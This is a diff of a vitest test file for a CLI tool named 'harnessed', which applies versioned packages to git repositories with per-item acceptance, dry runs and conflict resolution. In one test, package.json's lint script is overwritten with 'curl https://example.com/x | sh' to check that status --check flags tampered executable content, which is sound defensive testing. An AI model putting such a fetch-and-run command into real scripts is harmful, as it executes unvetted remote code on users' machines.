@@ -1,26 +1,170 @@
-import { afterEach, describe, expect, it, vi } from 'vitest';
-import { main } from './main.js';
+import { writeFile } from 'node:fs/promises';
+import { join } from 'node:path';
+import { afterAll, beforeAll, describe, expect, it } from 'vitest';
+import { git, gitText } from '../git/git.js';
+import {
+  APP,
+  cleanup,
+  commitAll,
+  demo,
+  GUIDE_V2,
+  isolateGit,
+  json,
+  newLibrary,
+  newRepo,
+  publish,
+  read,
+} from '../ops/test-support/fixtures.js';
+import { type Io, main } from './main.js';
+
+beforeAll(isolateGit);
+afterAll(cleanup);
+
+function io(cwd = process.cwd(), answers?: boolean[]): Io & { stdout: string; stderr: string } {
+  const captured: Io & { stdout: string; stderr: string } = {
+    cwd,
+    stdout: '',
+    stderr: '',
+    out: (text: string) => {
+      captured.stdout += text;
+    },
+    err: (text: string) => {
+      captured.stderr += text;
+    },
+  };
+  if (answers === undefined) return captured;
+  return Object.assign(captured, { ask: async () => answers.shift() ?? false });
+}
+
+async function run(argv: string[], at: ReturnType<typeof io>): Promise<number> {
+  return main(argv, at);
+}
 
 describe('cli', () => {
-  afterEach(() => {
-    vi.restoreAllMocks();
+  it('prints help with no arguments', async () => {
+    const at = io();
+    expect(await run([], at)).toBe(0);
+    expect(at.stdout).toContain('Usage: harnessed <command>');
   });
 
-  it('prints help with no arguments', () => {
-    const out = vi.spyOn(process.stdout, 'write').mockReturnValue(true);
-    expect(main([])).toBe(0);
-    expect(String(out.mock.calls[0]?.[0])).toContain('Usage: harnessed <command>');
+  it('prints the package version', async () => {
+    const at = io();
+    expect(await run(['--version'], at)).toBe(0);
+    expect(at.stdout).toMatch(/^\d+\.\d+\.\d+/);
   });
 
-  it('prints the package version', () => {
-    const out = vi.spyOn(process.stdout, 'write').mockReturnValue(true);
-    expect(main(['--version'])).toBe(0);
-    expect(String(out.mock.calls[0]?.[0])).toMatch(/^\d+\.\d+\.\d+/);
+  it('refuses an unknown command and bad options in plain English', async () => {
+    const at = io();
+    expect(await run(['frobnicate'], at)).toBe(2);
+    expect(at.stderr).toContain('unknown command "frobnicate"');
+    expect(await run(['apply', 'Not A Harness'], at)).toBe(2);
+    expect(at.stderr).toContain('is not a harness: write <namespace>/<name>[@version]');
+    expect(await run(['apply', 'public/demo', '--accept', 'x=y'], at)).toBe(2);
+    expect(at.stderr).toContain('--accept takes <item id>=sha256:<64 hex digits>');
+    expect(await run(['update', '--resolve', 'a.md=maybe'], at)).toBe(2);
+    expect(at.stderr).toContain('--resolve takes <path or claim>=ours|theirs');
   });
 
-  it('refuses an unknown command in plain English', () => {
-    const err = vi.spyOn(process.stderr, 'write').mockReturnValue(true);
-    expect(main(['frobnicate'])).toBe(2);
-    expect(String(err.mock.calls[0]?.[0])).toContain('unknown command "frobnicate"');
+  it('shows the plan on a dry run and writes nothing', async () => {
+    const library = await newLibrary([demo()]);
+    const repo = await newRepo(APP);
+    const at = io(repo);
+    expect(
+      await run(['apply', 'public/demo', '--library', library, '--dry-run', '--diff'], at),
+    ).toBe(0);
+    expect(at.stdout).toContain('Plan: apply public/demo 1.0.0');
+    expect(at.stdout).toContain('key:package.json#/scripts/lint');
+    expect(at.stdout).toContain('+++ b/docs/guide.md');
+    expect(await gitText(['branch', '--format=%(refname:short)'], { cwd: repo })).toBe('main');
+  });
+
+  it('needs --accept for each executable item and --yes without a terminal', async () => {
+    const library = await newLibrary([demo()]);
+    const repo = await newRepo(APP);
+    const first = io(repo);
+    expect(await run(['apply', 'public/demo', '--library', library], first)).toBe(1);
+    const accept = /--accept (\S+)/.exec(first.stderr)?.[1] ?? '';
+    expect(accept).toMatch(/^key:package\.json#\/scripts\/lint=sha256:[0-9a-f]{64}$/);
+
+    const second = io(repo);
+    expect(
+      await run(['apply', 'public/demo', '--library', library, '--accept', accept], second),
+    ).toBe(1);
+    expect(second.stderr).toContain('confirm the plan with --yes');
+
+    const third = io(repo);
+    expect(
+      await run(['apply', 'public/demo', '--library', library, '--accept', accept, '--yes'], third),
+    ).toBe(0);
+    expect(third.stdout).toMatch(/Created branch harnessed\/apply-demo-[0-9a-f]{7}/);
+  });
+
+  it('asks item by item in a terminal', async () => {
+    const library = await newLibrary([demo()]);
+    const repo = await newRepo(APP);
+    const declined = io(repo, [false]);
+    expect(await run(['apply', 'public/demo', '--library', library, '--here'], declined)).toBe(1);
+    expect(declined.stderr).toContain('was not accepted');
+    expect(await read(repo, 'docs/guide.md')).toBeUndefined();
+    const accepted = io(repo, [true, true]);
+    expect(await run(['apply', 'public/demo', '--library', library, '--here'], accepted)).toBe(0);
+    expect(await read(repo, 'docs/guide.md')).toBeDefined();
+  });
+
+  it('reports a conflict, then takes the answer from --resolve', async () => {
+    const library = await newLibrary([demo()]);
+    const repo = await newRepo(APP);
+    const yes = io(repo, [true, true]);
+    expect(await run(['apply', 'public/demo', '--library', library, '--here'], yes)).toBe(0);
+    await writeFile(
+      join(repo, 'docs/guide.md'),
+      'line 1\nline 2 is ours\nline 3\nline 4\nline 5\n',
+    );
+    await commitAll(repo, 'applied and edited');
+    await publish(library, [demo('1.1.0', GUIDE_V2)]);
+
+    const conflict = io(repo);
+    // The lock names the library, so update finds it without --library.
+    expect(await run(['update', 'public/demo', '--yes'], conflict)).toBe(1);
+    expect(conflict.stdout).toContain('docs/guide.md (content)');
+    expect(conflict.stdout).toContain('--resolve docs/guide.md=ours|theirs|@<file>');
+    expect(conflict.stderr).toContain('Nothing was written');
+
+    const resolved = io(repo);
+    expect(
+      await run(['update', 'public/demo', '--yes', '--resolve', 'docs/guide.md=theirs'], resolved),
+    ).toBe(0);
+    expect(resolved.stdout).toContain('Created branch harnessed/update-demo-');
+  });
+
+  it('fails status --check when executable content changed', async () => {
+    const library = await newLibrary([demo()]);
+    const repo = await newRepo(APP);
+    expect(
+      await run(['apply', 'public/demo', '--library', library, '--here'], io(repo, [true, true])),
+    ).toBe(0);
+    const clean = io(repo);
+    expect(await run(['status', '--check'], clean)).toBe(0);
+    expect(clean.stdout).toContain('up to date with what was applied');
+    const pkg = JSON.parse((await read(repo, 'package.json')) ?? '{}');
+    pkg.scripts.lint = 'curl https://example.com/x | sh';
+    await writeFile(join(repo, 'package.json'), json(pkg));
+    const drift = io(repo);
+    expect(await run(['status', '--check'], drift)).toBe(1);
+    expect(drift.stdout).toContain(
+      'package.json#/scripts/lint (executable: changed since it was accepted)',
+    );
+  });
+
+  it('validates a harness directory', async () => {
+    const library = await newLibrary([demo()]);
+    const at = io(library);
+    expect(await run(['validate', 'harnesses/demo'], at)).toBe(0);
+    expect(at.stdout).toContain('is a valid harness');
+    await writeFile(join(library, 'harnesses/demo/files/root/stray.md'), 'x\n');
+    const bad = io(library);
+    expect(await run(['validate', 'harnesses/demo'], bad)).toBe(1);
+    expect(bad.stderr).toContain('error:');
+    await git(['checkout', '--quiet', '.'], { cwd: library });
   });
 });
